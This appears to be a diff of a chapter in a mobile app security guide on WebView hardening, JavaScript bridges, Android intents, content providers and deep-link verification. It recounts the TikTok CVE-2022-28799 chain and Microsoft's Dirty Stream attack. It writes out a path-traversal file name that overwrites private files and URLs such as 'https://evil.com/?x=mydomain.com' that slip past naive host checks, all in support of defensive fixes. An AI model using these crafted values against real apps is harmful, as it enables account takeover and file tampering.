@@ -1,8 +1,8 @@
 ---
 part: 07
-last_verified: 2026-10-20
+last_verified: 2026-12-25
 volatility: medium
-recheck_because: "WebView, intent and deep-link behavior changes with each Android targetSdk (Play requires API 36 from 31 August 2026) and each iOS SDK; MASTG v2 is still renumbering platform tests; the OWASP LLM Top 10 was reordered in August 2026 and on-device model APIs change yearly"
+recheck_because: "WebView, intent and deep-link behavior changes with each Android targetSdk (Play requires API 36 from 31 August 2026) and each iOS SDK; MASTG v2 is still renumbering platform tests; the OWASP LLM Top 10 was reordered in August 2026; on-device model and agent APIs (AppFunctions, Siri AI) are in preview; Android 18 is in beta; Play contacts and local-network permission rules take effect during 2027; Kotlin Swift export is Beta"
 ---
 
 # Part 7: Platform surfaces and new frontiers
@@ -15,7 +15,7 @@ Most real findings in a mobile assessment are not broken cryptography. They are 
 
 In February 2022 Microsoft's researchers reported a flaw in TikTok for Android, an app with more than 1.5 billion installs across its two variants. A deep link made the app open a URL in its WebView. A server-side URL filter was meant to stop untrusted domains, and two extra query parameters bypassed it. The WebView exposed a JavaScript bridge with more than 70 methods. Any page it loaded could call them, and they returned authentication tokens and changed account data. One tap on a crafted link was enough to hijack an account. TikTok fixed it within a month as CVE-2022-28799 ([Microsoft, 2022](https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/)).
 
-Nothing in that chain was exotic. It was a deep link, a URL check, a bridge, and a WebView, all of them ordinary features. This chapter and the next are about each link in that chain:
+Nothing in that chain was exotic. It was a deep link, a URL check, a bridge, and a WebView, all of them ordinary features. By the end of this chapter you'll be able to say what a page inside your WebView can reach, and close everything it doesn't need. This chapter and the next cover each link in that chain:
 
 ```mermaid
 flowchart TB
@@ -30,7 +30,7 @@ flowchart TB
     B --> T
 ```
 
-*Figure 20: The TikTok one-click account takeover (CVE-2022-28799), hop by hop*
+*Figure 26: The TikTok one-click account takeover (CVE-2022-28799), hop by hop*
 
 A **WebView** is a browser engine embedded in your app. It's convenient: you reuse web content, ship changes without a release, and support both platforms with one implementation.
 
@@ -68,7 +68,7 @@ flowchart TB
     bridge --> native --> server
 ```
 
-*Figure 21: The JavaScript bridge trust boundary: origin check, then argument validation*
+*Figure 27: The JavaScript bridge trust boundary: origin check, then argument validation*
 
 The diagram shows two separate checks. An **origin check** stops content from other sites, such as the iframe. It does nothing about a script injected into *your own* page, which arrives with your origin. That's why your code still validates every argument, and why the server, not the bridge, decides whether the action is allowed.
 
@@ -92,7 +92,7 @@ Android offers three mechanisms. They differ in the one property that matters mo
 
 On iOS, a bridge is a **script message handler** registered on the `WKUserContentController`. Page JavaScript calls `window.webkit.messageHandlers.<name>.postMessage(...)`, and your `WKScriptMessageHandler` receives it.
 
-Three things make it safer.
+Four things make it safer.
 
 **Reply properly.** A common pattern is to answer by calling `evaluateJavaScript("window.receiveData('…')")`. That writes your reply into the page's global scope, where any script can replace `receiveData` first and intercept it. `WKScriptMessageHandlerWithReply` (iOS 14+) returns the value directly to the JavaScript `Promise` that made the call (`MASTG-BEST-0062`).
 
@@ -102,6 +102,11 @@ Three things make it safer.
 
 **Consider App-Bound Domains.** If a WebView should only ever show your own sites, list up to ten domains under the `WKAppBoundDomains` key in `Info.plist` and set `limitsNavigationsToAppBoundDomains = true` (iOS 14+). Navigation outside those domains then fails. Once the key exists, WebViews that haven't opted in lose script injection, custom style sheets, cookie manipulation, and message handlers entirely ([WebKit, 2020](https://webkit.org/blog/10882/app-bound-domains/)).
 
+**React Native and Flutter apps have the same bridge.** Their WebView plugins wrap the platform WebViews, so the same rules apply:
+
+- **React Native.** Setting the `onMessage` prop of `react-native-webview` adds a `window.ReactNativeWebView` object to the page ([reference](https://github.com/react-native-webview/react-native-webview/blob/master/docs/Reference.md#onmessage)). On Android the library registers it for every origin (`*`), so the origin check is yours ([source](https://github.com/react-native-webview/react-native-webview/blob/master/packages/react-native-webview/android/src/main/java/com/reactnativecommunity/webview/RNCWebView.java)). Compare `new URL(event.nativeEvent.url).origin` with your own origin before you read `event.nativeEvent.data`. Don't put secrets in `injectedJavaScriptObject`: every frame can read them.
+- **Flutter.** On Android, `addJavaScriptChannel` is built on `addJavascriptInterface` ([source](https://github.com/flutter/packages/tree/main/packages/webview_flutter/webview_flutter_android)). Every frame can call the channel, and the message carries no origin. Load only pages you control, and validate the message.
+
 #### How to do it safely, if you must
 
 Expose the **narrowest possible surface**: not a general `invoke(methodName, args)` gateway, but one function that does one thing. Every parameter arriving from JavaScript is untrusted input, exactly like a network response.
@@ -110,7 +115,7 @@ Never expose anything that reads files, returns credentials or tokens, or perfor
 
 ### 16.3 File access: the setting nobody remembers changing
 
-You can configure a WebView to read local files, and on Android it can read content providers by default. Combine that with a page an attacker can influence and you have local file exfiltration from inside your own app. `MASWE-0034` covers this. On Android, `MASTG-TEST-0250` to `0253` test both the static configuration and the runtime behavior. On iOS, watch for relaxed file-origin policies (`MASTG-TEST-0335`, `0336`) and `loadFileURL(_:allowingReadAccessTo:)` granting a whole directory when one file would do (`MASTG-TEST-0333`).
+You can configure a WebView to read local files. On Android it can also read content providers by default, unless your app targets API 38. Combine that with a page an attacker can influence and you have local file exfiltration from inside your own app. `MASWE-0034` covers this. On Android, `MASTG-TEST-0250` to `0253` test both the static configuration and the runtime behavior. On iOS, watch for two things. The first is a relaxed file-origin policy: code that turns on the private `allowFileAccessFromFileURLs` or `allowUniversalAccessFromFileURLs` setting with `setValue(_:forKey:)`, so script in one local file can read others (`MASTG-TEST-0335`, `0336`). The second is `loadFileURL(_:allowingReadAccessTo:)` granting a whole directory when one file would do (`MASTG-TEST-0333`).
 
 On Android, the defaults depend on your **`targetSdkVersion`**, not on the device the app runs on. Raising your target changes them.
 
@@ -120,28 +125,32 @@ On Android, the defaults depend on your **`targetSdkVersion`**, not on the devic
 | `allowFileAccess` | `true` if you target API 29 or lower; `false` from API 30 | `file:///android_asset/` and `file:///android_res/` stay reachable either way |
 | `allowFileAccessFromFileURLs` | `false` when targeting API 16+ | Deprecated in API 30 |
 | `allowUniversalAccessFromFileURLs` | `false` when targeting API 16+ | Deprecated in API 30. Turning it on lets script in a `file://` page read any origin, including other `file://` URLs and web sites |
-| `allowContentAccess` | **`true`, on every version** | The one people forget |
+| `allowContentAccess` | **`true`** if you target API 37 or lower; `false` from API 38 (Android 18, in beta) | The one people forget |
 | `domStorageEnabled` | `false` | |
-| `mixedContentMode` | `MIXED_CONTENT_NEVER_ALLOW` when targeting API 21+ | Keep it |
-| Safe Browsing | On by default where supported | Leave it on |
+| `mixedContentMode` | `MIXED_CONTENT_NEVER_ALLOW` when targeting API 21+ | Keep it. Mixed content is an `http` script or image inside an `https` page, and anyone on the network path can change it |
+| Safe Browsing | On by default where supported | Leave it on. It warns the user before a page that Google has classified as unsafe opens |
 
-Source: the [`WebSettings` reference](https://developer.android.com/reference/android/webkit/WebSettings).
+Sources: the [`WebSettings` reference](https://developer.android.com/reference/android/webkit/WebSettings), [Android 18 behavior changes](https://developer.android.com/about/versions/18/behavior-changes-18), and [Managing WebView objects](https://developer.android.com/develop/ui/views/layout/webapps/managing-webview).
+
+Cross-platform wrappers expose the same switches under other names. In `react-native-webview`, `allowFileAccess` and both `…FromFileURLs` props default to `false`, and `mixedContentMode` defaults to `never` ([reference](https://github.com/react-native-webview/react-native-webview/blob/master/docs/Reference.md)). A finding there is usually a line that turned one on.
 
 If you need to show bundled HTML, don't use `file://` at all. **`WebViewAssetLoader`** (AndroidX WebKit) serves your assets and resources over `https://appassets.androidplatform.net/...`. The content then has a normal web origin, the same-origin policy applies, and none of the file-access switches need turning on. This is what `MASTG-BEST-0011` recommends. The iOS equivalent is `MASTG-BEST-0033`. If you must use `loadFileURL`, grant read access to the narrowest directory that works.
 
 ### 16.4 Loading untrusted content
 
-`MASWE-0035` is "WebViews Loading Untrusted Content". The failure usually arrives through a chain, as it did for TikTok: a deep link carries a URL parameter, your code passes it to `loadUrl`, and now an attacker chooses what runs in your WebView.
+`MASWE-0035` is "WebViews Loading Untrusted Content". The failure usually arrives through a chain, as it did for TikTok. A deep link carries a URL parameter. Your code passes it to `loadUrl`. Now an attacker chooses what runs in your WebView.
 
 **Validate any URL before loading it** against an allowlist of exact hosts you control, and require `https`. Don't use a blocklist, and don't use `contains("mydomain.com")`, which `https://evil.com/?x=mydomain.com` and `https://mydomain.com.evil.com` both pass. Parse the URL with the platform parser and compare the parsed host.
 
 **Handle navigation.** Intercept it and decide whether each navigation is permitted, rather than letting the page take your WebView anywhere. On Android that is `shouldOverrideUrlLoading` (`MASTG-TEST-0398`, `0400`). On iOS it is `WKNavigationDelegate.webView(_:decidePolicyFor:decisionHandler:)` (`MASTG-TEST-0332`, "Attacker-Controlled URI in WebViews").
 
-> **Trap:** `shouldOverrideUrlLoading` is **not called for URLs you load yourself with `loadUrl()`**, nor for POST requests. It covers navigations started by the page, by a user tap, or by a redirect. So the allowlist has to run in two places: before your own `loadUrl` call, and in the callback.
+> **Trap:** `shouldOverrideUrlLoading` is **not called for URLs you load yourself with `loadUrl()`**, nor for POST requests. It covers navigations started by the page, by a user tap, or by a redirect. So the allowlist has to run in two places: before your own `loadUrl` call, and in the callback. React Native has the same gap: on Android, `onShouldStartLoadWithRequest` isn't called for the first load.
 
-**Never ignore TLS errors.** `onReceivedSslError` calling `proceed()` disables certificate validation for that WebView. Google's reference is blunt: call `cancel()` and never proceed past errors. Developers add it to silence a development warning, and it survives to production because nothing visibly breaks (`MASTG-TEST-0284`, `MASTG-DEMO-0056`). On iOS the equivalent is a `WKNavigationDelegate` that accepts any server certificate (`MASTG-TEST-0397`, `MASTG-DEMO-0155`). If you take one thing from this chapter, take this one.
+In `react-native-webview`, the `originWhitelist` prop lists the origins a page may navigate to. Its default allows every `http` and `https` site, so replace it with your own hosts, and never use `['*']` ([reference](https://github.com/react-native-webview/react-native-webview/blob/master/docs/Reference.md#originwhitelist)).
 
-**Disable JavaScript when you don't need it** (`MASTG-BEST-0012`), and on Android **disable content provider access** (`MASTG-BEST-0013`), because it defaults to on.
+**Never ignore TLS errors.** `onReceivedSslError` calling `proceed()` disables certificate validation for that WebView. Google's reference is blunt: call `cancel()` and never proceed past errors. Developers add it to silence a development warning, and it survives to production because nothing visibly breaks (`MASTG-TEST-0284`, `MASTG-DEMO-0056`). In Flutter, the same mistake is calling `proceed()` inside `onSslAuthError`. On iOS the equivalent is a `WKNavigationDelegate` that accepts any server certificate (`MASTG-TEST-0397`, `MASTG-DEMO-0155`). If you take one thing from this chapter, take this one.
+
+**Disable JavaScript when you don't need it** (`MASTG-BEST-0012`), and on Android **disable content provider access** (`MASTG-BEST-0013`), because it defaults to on for every target below API 38.
 
 > **In practice:** pinning doesn't transfer cleanly to WebViews. On Android, network security configuration covers WebView traffic but OkHttp's `CertificatePinner` does not. On iOS, nothing you configure pins `WKWebView` traffic. §8.6 has the detail.
 
@@ -159,12 +168,21 @@ The guidance is direct: **render sensitive UI as native views over the WebView**
 
 - **Android.** Since WebView 113, web contents debugging switches on automatically for apps marked `android:debuggable="true"`. Otherwise it's off unless something calls `WebView.setWebContentsDebuggingEnabled(true)`. The finding is almost always a library or a leftover line calling it unconditionally.
 - **iOS.** From iOS 16.4, `WKWebView.isInspectable` defaults to `false`, even in debug builds, for apps built with the iOS 16.4 SDK or later. You opt in per WebView ([WebKit, 2023](https://webkit.org/blog/13936/enabling-the-inspection-of-web-content-in-apps/)). The finding is `isInspectable = true` shipped outside `#if DEBUG`.
+- **React Native and Flutter.** Tie the switch to the build: `webviewDebuggingEnabled={__DEV__}` in React Native, `AndroidWebViewController.enableDebugging(kDebugMode)` in Flutter. Both default to off.
 
 **Remove `UIWebView`.** Apple deprecated it in iOS 12. The App Store has rejected new apps that use it since April 2020, and app updates since December 2020 ([Apple](https://developer.apple.com/news/?id=12232019b)). If a static scan still finds it, an old SDK is dragging it in (`MASTG-BEST-0032`, `MASTG-TEST-0331`, `MASTG-DEMO-0094`). `WKWebView` runs web content in a separate process, so compromised content doesn't touch the rest of your app directly.
 
 ### 16.7 A short checklist you can hold in your head
 
-Does this WebView load only content I control? Does it have a bridge, and if so, is it origin-scoped, minimal, and validated? Is file and content access off? Is JavaScript needed? Do I check URLs before `loadUrl` *and* on navigation? Do I ever proceed past a TLS error? Is sensitive input native rather than in the page? Do I clear state on logout? Is debugging off in release?
+1. Does this WebView load only content I control?
+2. Does it have a bridge, and if so, is it origin-scoped, minimal, and validated?
+3. Is file and content access off?
+4. Is JavaScript needed?
+5. Do I check URLs before `loadUrl` *and* on navigation?
+6. Do I ever proceed past a TLS error?
+7. Is sensitive input native rather than in the page?
+8. Do I clear state on logout?
+9. Is debugging off in release?
 
 If you can answer those nine questions about every WebView in your app, you're ahead of most teams.
 
@@ -181,7 +199,7 @@ import android.webkit.WebView
 webView.settings.apply {
     javaScriptEnabled = false            // turn on only if the page needs it
     allowFileAccess = false              // default false only when targeting API 30+
-    allowContentAccess = false           // defaults to true on every version
+    allowContentAccess = false           // defaults to true unless you target API 38+
     domStorageEnabled = false            // on only if needed
     // allowFileAccessFromFileURLs / allowUniversalAccessFromFileURLs are deprecated
     // and already false when targeting API 16+. Never set them to true.
@@ -471,7 +489,24 @@ Relevant tests: `MASTG-TEST-0227`, `0250`–`0253`, `0284`, `0334`, `0398`, `040
 
 In 2024 Microsoft described a pattern it called **Dirty Stream**. Android apps that accept files shared by other apps often ask the sender's content provider for the file's name, then save the file under that name. A malicious app returned a name like `../../shared_prefs/settings.xml`. The receiving app wrote attacker-controlled content over its own private files. Depending on the file overwritten, that meant stolen tokens or code execution. Microsoft found the pattern in apps on Google Play with more than four billion combined installs, including Xiaomi File Manager and WPS Office ([Microsoft, 2024](https://www.microsoft.com/en-us/security/blog/2024/05/01/dirty-stream-attack-discovering-and-mitigating-a-common-vulnerability-pattern-in-android-apps/)).
 
-The bug wasn't in the cryptography. The app trusted something another app told it.
+```mermaid
+sequenceDiagram
+    participant M as Malicious app
+    participant A as Your app
+    participant F as Your private files
+    M->>A: Shares content://evil/1
+    A->>M: What is the file called?
+    M-->>A: ../shared_prefs/settings.xml
+    Note over A,F: Saves to cache/ + name.<br/>The ../ leads out of cache/.
+    A->>F: Overwrites settings.xml
+    Note over A,F: Fix: generate the name,<br/>check the final path
+```
+
+*Figure 28: Dirty Stream: a file name chosen by another app overwrites your private file*
+
+Each `../` in the name climbs one folder up, so the attacker adds as many as your save folder needs.
+
+The bug wasn't in the cryptography. The app trusted something another app told it. By the end of this chapter you'll be able to list every way another app can reach yours, and decide what each one may do.
 
 **IPC**, or inter-process communication, is how apps talk to each other and to the system. It's useful, and it's also a way into your app. Every entry point needs access control and a check on who is calling.
 
@@ -497,7 +532,9 @@ An **intent** is a message asking the system to start a component or deliver an 
 
 Implicit intents are the risk. For internal communication, always use explicit intents (`MASTG-BEST-0056`). Another app that registered for the same action can intercept an implicit intent meant for your own component (`MASTG-TEST-0372`, `MASTG-DEMO-0136`, `MASTG-DEMO-0140`). Since Android 14, if you target API 34, implicit intents are delivered only to exported components, so this mistake now tends to fail loudly with an `ActivityNotFoundException` rather than silently. It doesn't stop interception: if another app exports a matching component, the intent still reaches it.
 
-Two related failures. **Sensitive data in implicit intent extras** (`MASTG-TEST-0374`, `MASTG-DEMO-0138`): whatever you attached is now readable by whichever app received it. And **not validating what comes back** (`MASTG-TEST-0375`). This is Dirty Stream: you fire an implicit intent to pick a file, a malicious app answers with a crafted name, and you write to a path of the attacker's choosing (`MASTG-DEMO-0139`, `MASTG-DEMO-0141`). Microsoft's fix is the right one. Ignore the name the other app gives you, generate your own, and confirm the canonical path is inside your directory (§19.8).
+Two related failures. **Sensitive data in implicit intent extras** (`MASTG-TEST-0374`, `MASTG-DEMO-0138`): whatever you attached is now readable by whichever app received it. And **not validating what comes back** (`MASTG-TEST-0375`). This is Dirty Stream: you fire an implicit intent to pick a file, a malicious app answers with a crafted name, and you write to a path of the attacker's choosing (`MASTG-DEMO-0139`, `MASTG-DEMO-0141`). Microsoft's fix is the right one. Ignore the name the other app gives you, generate your own, and confirm the canonical path is inside your directory (§19.8). The **canonical path** is the real location, after every `..` and symbolic link is resolved.
+
+Broadcasts leak the same way. `sendBroadcast` with an implicit intent delivers to every app that registered for the action. For an internal event, call `intent.setPackage(packageName)` first, or require a signature permission from the receiver ([Android Developers](https://developer.android.com/develop/background-work/background-tasks/broadcasts)).
 
 `MASTG-BEST-0057`, sanitize data coming from external components, is the general fix. Treat every intent extra like a query parameter from the internet.
 
@@ -506,6 +543,25 @@ The platform is tightening intent resolution step by step. Google calls the prog
 #### Intent redirection: forwarding what you were handed
 
 **Intent redirection** happens when your app takes an intent out of another intent's extras, or builds one from a string it was given, and starts it. The nested intent runs *as your app*. It can reach your non-exported components. If it carries `FLAG_GRANT_READ_URI_PERMISSION` and a `content://` URI pointing at one of your providers, it can hand the attacker access to your private data.
+
+```mermaid
+flowchart TB
+    evil["<small>MALICIOUS APP</small><br/>Sends an intent with a second<br/>intent hidden in its extras"]:::ext
+    exp["<small>YOUR APP, EXPORTED</small><br/>Activity takes the hidden intent<br/>out and starts it"]:::app
+    os["<small>ANDROID OS</small><br/>Sees your app as the sender"]:::os
+    priv["<small>YOUR APP, NOT EXPORTED</small><br/>Private activity opens"]:::app
+    prov["<small>YOUR APP, NOT EXPORTED</small><br/>Provider file is granted<br/>to the malicious app"]:::app
+    evil -.-x|"direct start: blocked"| priv
+    evil -->|"allowed"| exp
+    exp -->|"startActivity(hidden intent)"| os
+    os --> priv
+    os -->|"if the intent carries<br/>a URI grant flag"| prov
+    classDef ext fill:#FDECEC,stroke:#B83232,color:#1B1F23
+    classDef app fill:#EEF3FB,stroke:#2F5597,color:#1B1F23
+    classDef os fill:#F1F3F5,stroke:#5F6B7A,color:#1B1F23
+```
+
+*Figure 29: Intent redirection: your exported activity opens a door the attacker can't open directly*
 
 Don't build features that forward nested intents. If you must, check where the intent resolves to, strip the grant flags, or run it through AndroidX's `IntentSanitizer` ([Android Developers](https://developer.android.com/privacy-and-security/risks/intent-redirection)). Android 16 adds default hardening against the common redirection patterns for all apps, with `Intent.removeLaunchSecurityProtection()` as an explicit opt-out. Treat that as a safety net, not a design.
 
@@ -525,7 +581,7 @@ The platform has closed most of the gap for you, if you keep your target current
 | 34 (Android 14) | Creating a **mutable** `PendingIntent` whose intent names no component or package throws an exception |
 | 35 (Android 15) | `PendingIntent` creators block background activity launches by default |
 
-Google Play has required new apps and updates to target API 36 since 31 August 2026 ([Google Play](https://developer.android.com/google/play/requirements/target-sdk)). So for phone and tablet apps on Play, every row above is now mandatory, not optional. Apps granted an extension have until 1 November 2026, and Wear OS, Automotive OS, TV, and XR apps have lower floors.
+Google Play has required new apps and updates to target API 36 since 31 August 2026 ([Google Play](https://developer.android.com/google/play/requirements/target-sdk)). So for phone and tablet apps on Play, every row above is now mandatory, not optional. The extension some apps were granted ended on 1 November 2026. The next step is API 37, required for new apps and updates from August 2027 ([Android Developers](https://developer.android.com/blog/posts/google-play-adaptive-quality-standards)). The floor is lower elsewhere: API 35 for Wear OS and Automotive OS, API 34 for TV and XR.
 
 If you need a mutable one, for example for an inline notification reply, make the base intent explicit.
 
@@ -535,9 +591,13 @@ A **content provider** exposes structured data through a URI interface, usually 
 
 **SQL injection.** If you build a query by concatenating a caller-supplied selection string, the caller controls your SQL. Use parameterized queries (`MASTG-BEST-0039`, `MASTG-TEST-0339`, `MASTG-DEMO-0102`).
 
-**Missing access control.** An exported provider with no read or write permission is readable by every app on the device (`MASTG-BEST-0049`, `MASTG-TEST-0355`, `0356`, `MASTG-DEMO-0121`). Make most providers `android:exported="false"`, and share individual items through URI grants instead.
+**Missing access control.** An exported provider with no read or write permission is readable by every app on the device (`MASTG-BEST-0049`, `MASTG-TEST-0355`, `0356`, `MASTG-DEMO-0121`). Make most providers `android:exported="false"`, and share individual items through URI grants instead. If you export one, set both `android:readPermission` and `android:writePermission`. Setting only the read permission leaves inserts, updates, and deletes open to every app ([Android Developers](https://developer.android.com/guide/topics/manifest/provider-element)).
 
 **Oversharing through `FileProvider`.** `FileProvider` shares files by granting temporary URI permissions. You must declare it with `android:grantUriPermissions="true"`. That's fine, because the grant covers only the URI you choose to share. The danger is in `file_paths.xml`. `<root-path>` exposes the whole filesystem, and `path="."` exposes an entire directory tree. Configure the paths too broadly and a caller can request a URI outside the intended directory, including your databases (`MASTG-TEST-0357`, `MASTG-DEMO-0122`, `MASTG-DEMO-0123`). Scope `file_paths.xml` to the narrowest directory that works, and grant read without write unless the recipient must write ([Android Developers](https://developer.android.com/privacy-and-security/risks/file-providers)).
+
+The same rule applies to `<grant-uri-permission>` in your own provider: `android:path="/"` or a broad `pathPrefix` lets a grant cover everything, so name the one subtree you share.
+
+Grant access explicitly, with `FLAG_GRANT_READ_URI_PERMISSION` on the intent, plus `FLAG_GRANT_WRITE_URI_PERMISSION` when a camera app must write the photo. Until now the system added that grant for you on `ACTION_SEND`, `ACTION_SEND_MULTIPLE`, and image-capture intents. Android 18, in beta, stops doing so for apps targeting API 38 ([Android 18 behavior changes](https://developer.android.com/about/versions/18/behavior-changes-18)). You can find these places now: on an Android 17 device, StrictMode's `detectImplicitUriPermissionGrant()` reports each one ([Android Developers](https://developer.android.com/reference/android/os/StrictMode.VmPolicy.Builder)).
 
 ### 17.5 Deep links, and the verification that makes them safe
 
@@ -549,31 +609,36 @@ A **verified https link** is tied to a domain you control. Android calls these *
 
 ```mermaid
 sequenceDiagram
-    participant OS as Device OS
-    participant Web as example.com (your server)
     participant U as User
+    participant OS as Device OS
     participant App as Your app
-    participant API as Your backend
-    Note over OS,Web: At install, then periodically
-    OS->>Web: GET /.well-known/assetlinks.json or apple-app-site-association
-    Web-->>OS: This package and signing key, or this app ID, may open these paths
-    U->>OS: Taps https://example.com/transfer?to=X&amount=Y
-    OS->>App: Verified: route to the app, not the browser
-    Note over App: Validate every parameter, check session
-    App->>U: Show confirmation, step-up auth
-    U->>App: Confirms
-    App->>API: Request (server re-checks everything)
+    participant S as Your server
+    Note over OS,S: At install, then periodically
+    OS->>S: GET the association file from your domain
+    S-->>OS: This app may open these paths
+    Note over U,S: Later: anyone can send the user a link
+    U->>OS: Taps /transfer?to=X
+    OS->>App: Verified: open the app
+    Note over App: Validate parameters,<br/>check the session
+    App->>U: Confirm, step-up auth
+    U->>App: Approves
+    App->>S: Request
+    Note over S: Checks everything again
 ```
 
-*Figure 22: A verified deep link: the OS proves the destination, your code still validates the parameters*
+*Figure 30: A verified deep link: the OS proves the destination, your code still validates the parameters*
 
-The top half proves the link reached the right app. The bottom half is still your job, because the *sender* of the link can be anyone.
+The first half (the association file) proves the link reached the right app. Everything after the tap is still your job, because the *sender* of the link can be anyone.
 
-**On Android**, add `android:autoVerify="true"` to an intent filter with `https` data, and host a Digital Asset Links file at `https://<host>/.well-known/assetlinks.json` listing your package name and signing certificate fingerprint. Since Android 12, a web link that isn't verified opens in the browser rather than showing a chooser. The user can still manually approve an unverified app for a domain in settings, so "verified" is the strong state and "approved" is a user choice ([Android Developers](https://developer.android.com/training/app-links/verify-applinks)). On Android 15 and later, with Google services, **Dynamic App Links** let you add path, query, and fragment rules to `assetlinks.json` under `relation_extensions` → `dynamic_app_link_components`. Android merges them with the manifest's filters, so you can change which paths on your declared hosts open the app without shipping a release, but not add hosts. Older versions ignore the field ([Android Developers](https://developer.android.com/training/app-links/configure-assetlinks)).
+**On Android**, add `android:autoVerify="true"` to an intent filter with `https` data, and host a Digital Asset Links file at `https://<host>/.well-known/assetlinks.json` listing your package name and signing certificate fingerprint. Since Android 12, a web link that isn't verified opens in the browser rather than showing a chooser. The user can still manually approve an unverified app for a domain in settings, so "verified" is the strong state and "approved" is a user choice ([Android Developers](https://developer.android.com/training/app-links/verify-applinks)).
+
+On Android 15 and later, with Google services, **Dynamic App Links** let you add path, query, and fragment rules to `assetlinks.json` under `relation_extensions` → `dynamic_app_link_components`. Android merges them with the manifest's filters, so you can change which paths on your declared hosts open the app without shipping a release, but not add hosts. Older versions ignore the field ([Android Developers](https://developer.android.com/training/app-links/configure-assetlinks)).
 
 > **Trap:** if you use Play App Signing, Google signs the APKs users install, not you. The fingerprint in `assetlinks.json` must be the **app signing key** certificate from Play Console, not your upload key. Get it wrong and verification fails on every Play install while working perfectly on your debug build.
 
-**On iOS**, add the Associated Domains entitlement (`applinks:example.com`) and host an `apple-app-site-association` file at `https://example.com/.well-known/apple-app-site-association`. Serve it over HTTPS with a valid certificate and **no redirects**. Since iOS 14, devices don't fetch the file from your server. They fetch it from an Apple-managed CDN, which requests it within 24 hours; devices check for updates about once a week. A fix to the file therefore doesn't take effect instantly. During development, `applinks:example.com?mode=developer` bypasses the CDN ([Apple](https://developer.apple.com/documentation/xcode/supporting-associated-domains)).
+**On iOS**, add the Associated Domains entitlement (`applinks:example.com`) and host an `apple-app-site-association` file at `https://example.com/.well-known/apple-app-site-association`. Serve it over HTTPS with a valid certificate and **no redirects**.
+
+Since iOS 14, devices don't fetch the file from your server. They fetch it from an Apple-managed CDN, which requests it within 24 hours; devices check for updates about once a week. A fix to the file therefore doesn't take effect instantly. During development, `applinks:example.com?mode=developer` bypasses the CDN ([Apple](https://developer.apple.com/documentation/xcode/supporting-associated-domains)).
 
 **Use verified https links.** `MASTG-BEST-0070` covers `autoVerify` and Digital Asset Links. `MASTG-TEST-0393` tests for unverified App Links (`MASTG-DEMO-0151`). `MASWE-0029` is "Insecure Deep Links".
 
@@ -582,6 +647,8 @@ The top half proves the link reached the right app. The bottom half is still you
 - Validate every parameter (`MASTG-BEST-0071` for Android, `MASTG-BEST-0072` for Universal Links; tested by `MASTG-TEST-0394`, `0395`, and `0370`).
 - Never let a deep link parameter become a URL you load in a WebView without allowlisting (§16.4). That is exactly the TikTok chain.
 - Never let a deep link bypass authentication or confirmation. If `https://example.com/transfer?to=X&amount=Y` executes while the user is logged in, an attacker sends that link and the user taps it. Sensitive actions require confirmation and step-up authentication however the screen was reached.
+- Map each link to a screen you name in code. Don't pass the raw URL to your navigator. This applies to React Native's `Linking` and to Flutter's router too: both hand you the same attacker-supplied string *(reasoned)*.
+- Don't receive a sign-in callback on a custom scheme if you can avoid it. From iOS 17.4, `ASWebAuthenticationSession` accepts an `https` callback on your associated domain ([Apple](https://developer.apple.com/documentation/authenticationservices/aswebauthenticationsession/callback)). If you must use a scheme, PKCE protects the code (Chapter 0.3).
 - On iOS, for custom URL schemes, check the **source application** where it helps (`MASTG-BEST-0055`, `MASTG-TEST-0371`). Apple only fills `sourceApplication` when the caller belongs to your own developer team, so it can restrict a scheme to your own app suite but can't identify third parties.
 
 ### 17.6 The other channels people forget
@@ -590,19 +657,25 @@ The top half proves the link reached the right app. The bottom half is still you
 
 **App Groups (iOS).** App extensions (widgets, share extensions, keyboards) run in separate processes and share data with your app through an App Group container. Every member of the group can read that container, and it isn't protected the way you might assume. Keep secrets in the Keychain with an access group rather than in shared files (`MASTG-BEST-0068`, `MASTG-TEST-0388`, which maps to `MASWE-0001`).
 
-**Custom keyboards (iOS).** A third-party keyboard with full access can see what users type and send it off the device. Secure text fields always use the system keyboard. For other sensitive fields, keep input on the system keyboard (`MASTG-BEST-0069`) or refuse third-party keyboards app-wide with `application(_:shouldAllowExtensionPointIdentifier:)` returning `false` for `.keyboard` (`MASTG-TEST-0389`, `0390`). This is what `MASWE-0031`, "Allowing Untrusted App Extensions", is about.
+**Custom keyboards (iOS).** A third-party keyboard with full access can see what users type and send it off the device. Secure text fields always use the system keyboard. For other sensitive fields, keep input on the system keyboard (`MASTG-BEST-0069`) or refuse third-party keyboards app-wide with `application(_:shouldAllowExtensionPointIdentifier:)` returning `false` for `.keyboard` (`MASTG-TEST-0389`, `0390`). This is what `MASWE-0031`, "Allowing Untrusted App Extensions", is about. If you *ship* a keyboard, leave `RequestsOpenAccess` at its default of `false` unless a feature needs the network ([Apple](https://developer.apple.com/documentation/uikit/configuring-open-access-for-a-custom-keyboard)).
 
-**Accessibility services.** An **accessibility service** is an app the user grants permission to read the screen and act on the user's behalf. That is exactly what banking malware wants. You can't stop the user granting it, but you can hide sensitive views from services that aren't genuine accessibility tools. `View.setAccessibilityDataSensitive(ACCESSIBILITY_DATA_SENSITIVE_YES)` (API 34+) limits a view to services that declare `isAccessibilityTool="true"`. Google's December 2025 guidance adds that on Android 16, `filterTouchesWhenObscured` now implies the same protection ([Android Developers Blog](https://android-developers.googleblog.com/2025/12/enhancing-android-security-stop-malware.html)). Google Play and Play Protect act against non-tools that claim the flag. See `MASWE-0040`.
+**Accessibility services.** An **accessibility service** is an app the user grants permission to read the screen and act on the user's behalf. That is exactly what banking malware wants. You can't stop the user granting it, but you can hide sensitive views from services that aren't genuine accessibility tools. `View.setAccessibilityDataSensitive(ACCESSIBILITY_DATA_SENSITIVE_YES)` (API 34+) limits a view to services that declare `isAccessibilityTool="true"`. In Compose, use `Modifier.semantics { isSensitiveData = true }`.
 
-**Overlay attacks (tapjacking).** Another app draws over yours, so the user thinks they're tapping your button and is tapping something else, or the reverse. Since Android 12, the system blocks touches that pass through most untrusted overlays from other apps, with an opacity caveat for some overlay types. Partial occlusion, where the overlay covers everything *except* your button, has no default protection ([Android Developers](https://developer.android.com/privacy-and-security/risks/tapjacking)). Protect sensitive screens with `Window.setHideOverlayWindows(true)` (API 31+, requires the `HIDE_OVERLAY_WINDOWS` permission) and `filterTouchesWhenObscured` on the critical views. See `MASWE-0039`, `MASTG-BEST-0040`, `MASTG-TEST-0340` (which replaces the deprecated `MASTG-TEST-0035`), `MASTG-DEMO-0103`, and `MASTG-DEMO-0105`.
